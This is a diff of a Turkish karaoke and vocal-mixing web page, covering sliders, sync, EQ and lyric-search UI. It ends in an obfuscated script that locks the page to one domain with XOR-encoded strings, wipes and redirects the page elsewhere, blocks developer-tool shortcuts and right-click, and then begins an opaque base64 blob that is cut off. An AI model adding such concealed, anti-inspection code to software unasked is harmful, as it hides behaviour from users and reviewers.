+          <button id="profRadyo" class="mini-btn" onclick="setVocalProfile('RADYO')">RADYO</button>
+        </div>
+
+        
+        <div class="seg-grid-2">
+          <button class="mini-btn active-amber" style="padding:7px;" onclick="runAutoProMix()">⚡ OTO MİKS (AKILLI DENGE)</button>
+          <button id="btnDraftPocket" class="mini-btn active-cyan" style="padding:7px;" onclick="toggleDraftPocket()">CEP (VOKAL YERİ): ON</button>
+        </div>
+
+        <div class="slider-block">
+          <div class="slider-head">
+            <span class="slider-title" style="font-size:10.5px;">SENİN SESİN (VOKAL)</span>
+            <span id="valDraftVocal" class="mono" style="font-size:11px;font-weight:900;color:var(--green);">%165</span>
+          </div>
+          <input type="range" id="slDraftVocal" min="0" max="350" value="165" style="--thumb-color:var(--green);">
+        </div>
+
+        <div class="slider-block">
+          <div class="slider-head">
+            <span class="slider-title" style="font-size:10.5px;">ARKA PLAN MÜZİK</span>
+            <span id="valDraftMusic" class="mono" style="font-size:11px;font-weight:900;color:var(--cyan);">%72</span>
+          </div>
+          <input type="range" id="slDraftMusic" min="0" max="150" value="72" style="--thumb-color:var(--cyan);">
+        </div>
+
+        <div class="seg-grid-2">
+          <div class="slider-block">
+            <div class="slider-head">
+              <span class="slider-title" style="font-size:10.5px;">KARAOKE EKO (REVERB)</span>
+              <span id="valDraftReverb" class="mono" style="font-size:11px;font-weight:900;color:var(--amber);">%28</span>
+            </div>
+            <input type="range" id="slDraftReverb" min="0" max="100" value="28" style="--thumb-color:var(--amber);">
+          </div>
+          <div class="slider-block">
+            <div class="slider-head">
+              <span class="slider-title" style="font-size:10.5px;">DOUBLER (DOLGUN)</span>
+              <span id="valDraftDoubler" class="mono" style="font-size:11px;font-weight:900;color:var(--cyan);">%25</span>
+            </div>
+            <input type="range" id="slDraftDoubler" min="0" max="100" value="25" style="--thumb-color:var(--cyan);">
+          </div>
+        </div>
+
+        
+        <div class="slider-block">
+          <div class="slider-head">
+            <span id="syncRouteTag" class="mono" style="font-size:9.5px;font-weight:800;color:var(--muted);">VOKAL SENKRON</span>
+            <div class="row-gap">
+              <span id="valDraftSync" class="mono" style="font-size:10px;font-weight:900;color:var(--muted);">0 ms</span>
+              <button id="btnSaveSyncZero" class="mini-btn active-green hidden" onclick="saveCurrentSyncAsZero()">✓ 0 YAP</button>
+            </div>
+          </div>
+          <input type="range" id="slDraftSync" min="-1500" max="1500" step="10" value="0" style="--thumb-color:var(--crimson);">
+          <div style="display:grid;grid-template-columns:repeat(5,1fr);gap:5px;margin-top:4px;">
+            <button class="mini-btn" style="color:var(--crimson);" onclick="nudgeSync(-100)">-100</button>
+            <button class="mini-btn" style="color:var(--crimson);" onclick="nudgeSync(-25)">-25</button>
+            <button class="mini-btn active-green" onclick="setRelativeSync(0)">0</button>
+            <button class="mini-btn" style="color:var(--crimson);" onclick="nudgeSync(25)">+25</button>
+            <button class="mini-btn" style="color:var(--crimson);" onclick="nudgeSync(100)">+100</button>
+          </div>
+        </div>
+
+        <div class="seg-grid-3" style="margin-top:4px;">
+          <button id="btnDraftPreview" class="chip-btn cyan" style="justify-content:center;padding:10px;" onclick="toggleDraftPreview()">▶ DİNLE</button>
+          <button id="btnDraftSaveWav" class="chip-btn green" style="justify-content:center;padding:10px;" onclick="exportDraftMixWav()">💾 İNDİR (.WAV)</button>
+          <button class="chip-btn crimson" style="justify-content:center;padding:10px;" onclick="discardDraft()">✕ SİL</button>
+        </div>
+      </div>
+
+      
+      <div class="panel">
+        <div class="row-between">
+          <div>
+            <div class="mono" style="color:var(--cyan);font-size:11.5px;font-weight:900;">🎤 ŞARKI SÖZLERİ</div>
+            <div id="lyricsSourceLbl" class="mono" style="font-size:9px;color:var(--green);"></div>
+          </div>
+          <div class="row-gap">
+            <button class="mini-btn" onclick="openLyricsSearch()">🔍 ARA</button>
+            <button class="mini-btn" style="color:var(--amber);" onclick="document.getElementById('lrcFileInput').click()">📄 .LRC</button>
+            <button class="mini-btn active-cyan" onclick="openStageLyrics()">⛶ SAHNE</button>
+          </div>
+        </div>
+
+        <div id="lyricsBox" class="lyrics-box">
+          <div class="lyrics-empty">Şarkı yüklendiğinde sözler LRCLIB üzerinden otomatik aranır.</div>
+        </div>
+
+        <div id="lyricOffsetBar" class="row-gap hidden">
+          <span class="mono" style="font-size:9px;font-weight:800;color:var(--muted);">SÖZ ZAMAN:</span>
+          <button class="mini-btn" style="flex:1;color:var(--crimson);" onclick="adjustLyricOffset(-500)">-0.5s</button>
+          <button id="btnLyricOffsetVal" class="mini-btn active-green" style="flex:1;" onclick="resetLyricOffset()">0.0s</button>
+          <button class="mini-btn" style="flex:1;color:var(--cyan);" onclick="adjustLyricOffset(500)">+0.5s</button>
+        </div>
+      </div>
+    </div>
+
+    
+    <div id="paneEq" class="hidden" style="display:flex;flex-direction:column;gap:11px;">
+      <div class="panel">
+        <div class="row-between">
+          <span class="mono" style="font-size:11px;font-weight:800;color:var(--muted);">10-BANT STÜDYO MASTERING EQ</span>
+          <div class="row-gap">
+            <button id="btnCompToggle" class="mini-btn active-amber" onclick="toggleMasterComp()">COMP ON</button>
+            <button id="btnEqToggle" class="mini-btn active-green" onclick="toggleEqBypass()">EQ AKTİF</button>
+          </div>
+        </div>
+
+        <div id="eqPresetsRow" class="preset-scroll"></div>
+        <div id="eqBank" class="eq-bank"></div>
+
+        <div class="divider"></div>
+
+        <div class="seg-grid-2">
+          <div class="slider-block">
+            <div class="slider-head">
+              <span class="slider-title" style="font-size:10px;color:var(--muted);">SUB-BASS PUNCH</span>
+              <span id="valSubBass" class="mono" style="font-size:10.5px;font-weight:800;color:var(--crimson);">%18</span>
+            </div>
+            <input type="range" id="slSubBass" min="0" max="100" value="18" style="--thumb-color:var(--crimson);">
+          </div>
+          <div class="slider-block">
+            <div class="slider-head">
+              <span class="slider-title" style="font-size:10px;color:var(--muted);">3D STEREO SAHNE</span>
+              <span id="valStereoW" class="mono" style="font-size:10.5px;font-weight:800;color:var(--cyan);">%108</span>
+            </div>
+            <input type="range" id="slStereoW" min="60" max="150" value="108" style="--thumb-color:var(--cyan);">
+          </div>
+        </div>
+
+        <div class="slider-block">
+          <div class="slider-head">
+            <span class="slider-title" style="font-size:10px;color:var(--muted);">MASTER GAIN (PRE-AMP)</span>
+            <span id="valMasterGain" class="mono" style="font-size:11px;font-weight:800;color:var(--amber);">+0.0 dB</span>
+          </div>
+          <input type="range" id="slMasterGain" min="-60" max="60" value="0" style="--thumb-color:var(--amber);">
+        </div>
+      </div>
+    </div>
+  </section>
+
+  
+  <div id="stageOverlay" class="overlay hidden">
+    <div class="row-between" style="background:var(--panel);border:1px solid var(--border);border-radius:11px;padding:10px 12px;">
+      <div class="row-gap" style="min-width:0;flex:1;">
+        <button class="chip-btn cyan" onclick="closeStageLyrics()">← GERİ</button>
+        <div style="min-width:0;">
+          <div id="stageTrackTitle" class="track-name" style="font-size:13px;">Parça</div>
+          <div id="stageSub" class="mono" style="font-size:9.5px;color:var(--green);">KARAOKE SAHNE MODU</div>
+        </div>
+      </div>
+      <div class="row-gap">
+        <button class="mini-btn" onclick="openLyricsSearch()">🔍 ARA</button>
+        <button class="mini-btn" style="color:var(--amber);" onclick="document.getElementById('lrcFileInput').click()">.LRC</button>
+      </div>
+    </div>
+
+    <div id="stageLyricsBox" class="stage-lyrics-box"></div>
+
+    <div class="row-between" style="background:var(--panel);border:1px solid var(--border);border-radius:11px;padding:10px 14px;">
+      <span id="stageTime" class="mono" style="font-size:11.5px;font-weight:800;color:var(--cyan);">00:00 / 00:00</span>
+      <div class="row-gap">
+        <button id="stagePlayBtn" class="chip-btn cyan" onclick="togglePlayPause()">▶ OYNAT</button>
+        <button id="stageRecBtn" class="chip-btn green" onclick="handleRecButton()">● KAYDET</button>
+      </div>
+    </div>
+  </div>
+
+  
+  <div id="lyricsSearchModal" class="modal-backdrop hidden" onclick="if(event.target===this)closeLyricsSearch()">
+    <div class="modal-card">
+      <div class="row-between">
+        <span class="mono" style="color:var(--cyan);font-size:13px;font-weight:900;">🔍 ŞARKI SÖZÜ ARA (LRCLIB)</span>
+        <button class="mini-btn" onclick="closeLyricsSearch()">✕</button>
+      </div>
+      <div class="row-gap">
+        <input id="lyricsSearchInput" class="hud-input" type="text" placeholder="Sanatçı veya şarkı adı..." onkeydown="if(event.key==='Enter')searchLyricsManual()">
+        <button id="btnLyricsSearchGo" class="chip-btn cyan" onclick="searchLyricsManual()">BUL</button>
+      </div>
+      <div id="lyricsSearchStatus" class="mono" style="font-size:10px;color:var(--amber);"></div>
+      <div id="lyricsSearchResults" class="search-results"></div>
+    </div>
+  </div>
+
+  
+  <div id="countdownModal" class="modal-backdrop hidden">
+    <div class="modal-card" style="max-width:300px;align-items:center;text-align:center;">
+      <div class="mono" style="color:var(--amber);font-size:13px;font-weight:900;">KAYIT BAŞLIYOR</div>
+      <div id="countdownNum" class="countdown-num">3</div>
+      <button class="chip-btn crimson" onclick="cancelCountdown()">İPTAL</button>
+    </div>
+  </div>
+
+  <div id="toast" class="toast">Bilgi</div>
+
+
+<script>
+(function(){
+  var _d=function(a){return String.fromCharCode.apply(null,a.map(function(c){return c^73}))};
+  var _h=_d([58, 44, 42, 38, 63, 63, 63, 103, 46, 32, 61, 33, 60, 43, 103, 32, 38]);
+  var _r=_d([33, 61, 61, 57, 58, 115, 102, 102, 58, 44, 42, 38, 63, 63, 63, 103, 46, 32, 61, 33, 60, 43, 103, 32, 38, 102, 63, 38, 42, 40, 37, 61, 60, 39, 44, 103, 33, 61, 36, 37]);
+  var _kill=function(){
+    try{document.documentElement.innerHTML="";}catch(_e){}
+    try{if(window.top!==window.self)window.top.location.replace(_r);}catch(_e){}
+    try{window.location.replace(_r);}catch(_e){window.location.href=_r;}
+  };
+  var _inFrame=false;
+  try{_inFrame=(window.top!==window.self);}catch(_e){_inFrame=true;}
+  if(_inFrame){_kill();return;}
+  var _c=(window.location&&window.location.hostname?window.location.hostname:"").toLowerCase();
+  var _pr=(window.location&&window.location.protocol?window.location.protocol:"").toLowerCase();
+  if(_c!==_h||(_pr!=="https:"&&_pr!=="http:")){_kill();return;}
+  document.addEventListener("contextmenu",function(e){
+    if(e.target&&/^(INPUT|TEXTAREA)$/.test(e.target.tagName))return;
+    e.preventDefault();
+  },true);
+  document.addEventListener("keydown",function(e){
+    var k=(e.key||"").toUpperCase();
+    var cs=e.ctrlKey&&e.shiftKey;
+    if(k==="F12"||(cs&&(k==="I"||k==="J"||k==="C"||k==="K"))||(e.ctrlKey&&!e.altKey&&(k==="U"||k==="S"))){
+      e.preventDefault();e.stopPropagation();return false;
+    }
+  },true);
+  try{
+    console.clear();
+    console.log("%cDUR! %cSECOVVV TELIF HAKKI KORUMASI","color:#ff2a4b;font-size:28px;font-weight:900;","color:#00f0ff;font-size:18px;font-weight:800;");
+    console.log("%cBu sayfanin kaynak kodlari sifrelenmis ve "+_h+" alan adina kilitlenmistir. Izinsiz kopyalanmasi yasaktir.","color:#cbd5e1;font-size:13px;");
+  }catch(_e){}
+  if(false){
+    setInterval(function(){
+      var _t0=performance.now();
+      (function(){return false;}["constructor"]("debugger")());
+      if(performance.now()-_t0>120){_kill();}
+    },2500);
+  }
+  var _p=atob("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